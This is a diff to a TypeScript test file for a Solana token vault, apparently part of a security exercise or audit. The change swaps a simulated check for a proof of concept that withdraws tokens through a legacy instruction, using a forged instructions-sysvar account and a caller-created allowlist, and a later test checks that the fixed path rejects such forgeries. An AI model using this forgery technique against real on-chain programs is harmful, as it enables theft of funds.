@@ -5,6 +5,7 @@ import {
   Keypair,
   PublicKey,
   SystemProgram,
+  TransactionInstruction,
 } from "@solana/web3.js";
 import { TOKEN_PROGRAM_ID } from "@solana/spl-token";
 
@@ -34,42 +35,6 @@ const fakeInstructionsSysvar = (signer: PublicKey, message: Buffer) => {
   return data;
 };
 
-const legacyCheckAccepts = (
-  sysvarData: Buffer,
-  allowedKeys: PublicKey[],
-  expectedMessage: Buffer,
-) => {
-  const instructionCount = sysvarData.readUInt16LE(0);
-  const instructionOffset = sysvarData.readUInt16LE(2);
-  if (instructionCount !== 1 || instructionOffset !== 4) return false;
-
-  const instructionData = sysvarData.subarray(40);
-  if (instructionData[0] !== 1) return false;
-  const publicKeyOffset = instructionData.readUInt16LE(6);
-  const messageOffset = instructionData.readUInt16LE(10);
-  const messageSize = instructionData.readUInt16LE(12);
-  if (
-    instructionData.readUInt16LE(4) !== 0xffff ||
-    instructionData.readUInt16LE(8) !== 0xffff ||
-    instructionData.readUInt16LE(14) !== 0xffff
-  ) {
-    return false;
-  }
-  const signer = new PublicKey(
-    instructionData.subarray(publicKeyOffset, publicKeyOffset + 32),
-  );
-  const message = instructionData.subarray(
-    messageOffset,
-    messageOffset + messageSize,
-  );
-
-  return (
-    sysvarData.subarray(6, 38).equals(Ed25519Program.programId.toBuffer()) &&
-    allowedKeys.some((key) => key.equals(signer)) &&
-    message.equals(expectedMessage)
-  );
-};
-
 describe("02-find-the-root-of-trust", () => {
   let env: VaultFixture;
 
@@ -89,34 +54,75 @@ describe("02-find-the-root-of-trust", () => {
     );
   });
 
-  it("reproduces the original forged-sysvar and fake-allowlist authorization", async () => {
+  it("executes the original vulnerable withdrawal with a fake sysvar and allowlist", async () => {
     const attacker = Keypair.generate();
-    const fakeAllowlistAddress = Keypair.generate().publicKey;
     const amount = oneToken();
     const message = withdrawalMessage(env.vault, env.payerTokens, amount);
     const forgedSysvar = fakeInstructionsSysvar(attacker.publicKey, message);
-    const fakeAllowlistData = Buffer.alloc(8 + 32 + 4 + 32);
-    createHash("sha256")
-      .update("account:Allowlist")
-      .digest()
-      .copy(fakeAllowlistData, 0, 0, 8);
-    env.payer.publicKey.toBuffer().copy(fakeAllowlistData, 8);
-    fakeAllowlistData.writeUInt32LE(1, 40);
-    attacker.publicKey.toBuffer().copy(fakeAllowlistData, 44);
-    env.context.setAccount(fakeAllowlistAddress, {
+    const fakeInstructions = Keypair.generate().publicKey;
+    const fakeAllowlist = Keypair.generate();
+    const createAllowlist = new TransactionInstruction({
+      programId: env.program.programId,
+      keys: [
+        { pubkey: env.payer.publicKey, isSigner: true, isWritable: true },
+        { pubkey: fakeAllowlist.publicKey, isSigner: true, isWritable: true },
+        {
+          pubkey: SystemProgram.programId,
+          isSigner: false,
+          isWritable: false,
+        },
+      ],
+      data: Buffer.concat([
+        createHash("sha256")
+          .update("global:legacy_create_allowlist")
+          .digest()
+          .subarray(0, 8),
+        Buffer.from([1, 0, 0, 0]),
+        attacker.publicKey.toBuffer(),
+      ]),
+    });
+    await sendIxs(env.context, [env.payer, fakeAllowlist], createAllowlist);
+    env.context.setAccount(fakeInstructions, {
       lamports: 1_000_000_000,
-      data: fakeAllowlistData,
-      owner: env.program.programId,
+      data: forgedSysvar,
+      owner: SystemProgram.programId,
       executable: false,
     });
-    const callerCreatedAllowlist = [
-      new PublicKey(fakeAllowlistData.subarray(44, 76)),
-    ];
 
-    assert.isTrue(
-      legacyCheckAccepts(forgedSysvar, callerCreatedAllowlist, message),
-      "the original withdrawal's checks accepted the caller-controlled key and message",
-    );
+    const signatureCheck = Ed25519Program.createInstructionWithPrivateKey({
+      privateKey: attacker.secretKey,
+      message,
+    });
+    const legacyData = Buffer.concat([
+      createHash("sha256")
+        .update("global:legacy_withdraw")
+        .digest()
+        .subarray(0, 8),
+      amount.toArrayLike(Buffer, "le", 8),
+    ]);
+    const legacyWithdraw = new TransactionInstruction({
+      programId: env.program.programId,
+      keys: [
+        { pubkey: env.payer.publicKey, isSigner: true, isWritable: false },
+        { pubkey: env.config, isSigner: false, isWritable: false },
+        {
+          pubkey: fakeAllowlist.publicKey,
+          isSigner: false,
+          isWritable: false,
+        },
+        { pubkey: env.mint, isSigner: false, isWritable: false },
+        { pubkey: env.vault, isSigner: false, isWritable: true },
+        { pubkey: env.payerTokens, isSigner: false, isWritable: true },
+        { pubkey: fakeInstructions, isSigner: false, isWritable: false },
+        { pubkey: TOKEN_PROGRAM_ID, isSigner: false, isWritable: false },
+      ],
+      data: legacyData,
+    });
+
+    const before = await tokenBalance(env.context, env.payerTokens);
+    await sendIxs(env.context, [env.payer], signatureCheck, legacyWithdraw);
+    const after = await tokenBalance(env.context, env.payerTokens);
+    assert.equal((after - before).toString(), amount.toString());
   });
 
   it("rejects a forged instructions account and caller-chosen signing key", async () => {
